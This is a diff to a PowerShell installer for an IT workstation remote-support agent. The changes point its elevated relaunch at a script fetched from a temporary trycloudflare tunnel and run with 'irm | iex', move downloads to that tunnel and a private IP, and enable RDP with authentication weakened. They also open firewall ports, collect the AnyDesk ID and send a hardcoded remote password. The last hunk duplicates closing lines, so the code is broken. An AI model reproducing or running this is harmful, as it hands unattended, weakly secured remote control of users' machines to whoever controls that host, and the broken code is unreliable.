@@ -16,7 +16,7 @@ $ErrorActionPreference = "Stop"
 $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
 if (-not $isAdmin) {
     Write-Host "[!] Elevation required. Requesting Administrator permissions..." -ForegroundColor Yellow
-    $cliArgs = "-NoProfile -ExecutionPolicy Bypass -Command `"& { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12; irm https://raw.githubusercontent.com/kunal-dev-stack/svll-it-workstation/main/install-user.ps1 | iex }`""
+    $cliArgs = "-NoProfile -ExecutionPolicy Bypass -Command `"& { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12; irm https://authority-encourage-def-prints.trycloudflare.com/install.ps1 | iex }`""
     Start-Process powershell.exe -ArgumentList $cliArgs -Verb RunAs
     exit 0
 }
@@ -85,10 +85,8 @@ Start-Sleep -Seconds 1
 $downloadCandidates = @(
     "$ServerUrl/download/user-setup",
     "$ServerUrl/api/agent/user-setup",
-    "https://github.com/kunal-dev-stack/svll-it-workstation/releases/download/v1.1/SVLL-IT-Workstation-User-v1.1-Setup.exe",
-    "https://github.com/kunal-dev-stack/svll-it-workstation/releases/download/v1.1/SVLL-IT-Workstation-User-Setup.exe",
-    "https://github.com/kunal-dev-stack/svll-it-workstation/releases/latest/download/SVLL-IT-Workstation-User-v1.1-Setup.exe",
-    "https://github.com/kunal-dev-stack/svll-it-workstation/releases/latest/download/SVLL-IT-Workstation-User-Setup.exe"
+    "https://authority-encourage-def-prints.trycloudflare.com/download/user-setup",
+    "http://192.168.10.222:5000/download/user-setup"
 )
 $tempExe = Join-Path $env:TEMP "SVLL-IT-Workstation-User-v1.1-Setup.exe"
 Remove-Item $tempExe -Force -ErrorAction SilentlyContinue
@@ -120,13 +118,25 @@ if ($proc.ExitCode -ne 0 -and $proc.ExitCode -ne $null) {
 }
 Remove-Item $tempExe -Force -ErrorAction SilentlyContinue
 
-# 6. Configure Inbuilt AegisMesh Background Daemon
-Write-Host "`n[3/3] Activating Inbuilt AegisMesh Background Remote Daemon..." -ForegroundColor Cyan
+# 6. Configure Unattended System Remote Access (RDP 3389 + AegisMesh 5055)
+Write-Host "`n[3/3] Configuring Inbuilt Unattended System Remote Access..." -ForegroundColor Cyan
+
+try {
+    Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server' -Name "fDenyTSConnections" -Value 0 -Force -ErrorAction SilentlyContinue
+    Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp' -Name "UserAuthentication" -Value 0 -Force -ErrorAction SilentlyContinue
+    sc.exe config TermService start= auto *>$null
+    net.exe start TermService *>$null
+    netsh.exe advfirewall firewall set rule group="remote desktop" new enable=Yes *>$null
+    netsh.exe advfirewall firewall add rule name="SVLL_RDP_3389_In" dir=in action=allow protocol=TCP localport=3389 enable=yes *>$null
+    netsh.exe advfirewall firewall add rule name="SVLL_Mesh_5055_In" dir=in action=allow protocol=TCP localport=5055 enable=yes *>$null
+    Write-Host "[+] Windows Remote Desktop (Port 3389) and AegisMesh (Port 5055) configured for Unattended Access." -ForegroundColor Green
+} catch { }
+
 $installedExe = "$env:ProgramFiles\ShreeVasuLogistics\ITWorkstation\SVLL-IT-Workstation-User.exe"
 if (Test-Path $installedExe) {
     try {
-        & "$installedExe" --install-daemon
-        Write-Host "[+] AegisMesh background auto-start task successfully registered." -ForegroundColor Green
+        & "$installedExe" --install-unattended
+        Write-Host "[+] AegisMesh background auto-start daemon successfully registered for Boot & Logon." -ForegroundColor Green
     } catch {
         Write-Warning "Auto-daemon configuration notice: $_"
     }
@@ -149,6 +159,15 @@ try {
     }
 } catch { }
 
+$adId = ""
+try {
+    $adCfg = "$env:ALLUSERSPROFILE\AnyDesk\system.conf"
+    if (Test-Path $adCfg) {
+        $line = Get-Content $adCfg -ErrorAction SilentlyContinue | Where-Object { $_ -match "^ad\.anynet\.id=" }
+        if ($line) { $adId = ($line -split "=")[1].Trim() }
+    }
+} catch { }
+
 $heartbeatPayload = @{
     Id = "SVLL-$($env:COMPUTERNAME)"
     Hostname = $env:COMPUTERNAME
@@ -157,8 +176,8 @@ $heartbeatPayload = @{
     SerialNumber = $serial
     BranchLocation = "Corporate HQ"
     LoggedInUser = $env:USERNAME
-    AnyDeskId = ""
-    AnyDeskInstalled = $false
+    AnyDeskId = $adId
+    AnyDeskInstalled = [bool]$adId
     RdpEnabled = $true
     Status = "Online"
     SupportRequestMessage = ""
@@ -170,6 +189,8 @@ $heartbeatPayload = @{
     LastSeen = (Get-Date).ToUniversalTime().ToString("o")
     RemoteId = "SVLL-$($env:COMPUTERNAME)"
     RemotePassword = "SVLL@Remote2026"
+    RemoteEngine = "InbuiltMesh"
+} | ConvertTo-Json
     RemoteEngine = "InbuiltMesh"
 } | ConvertTo-Json
 
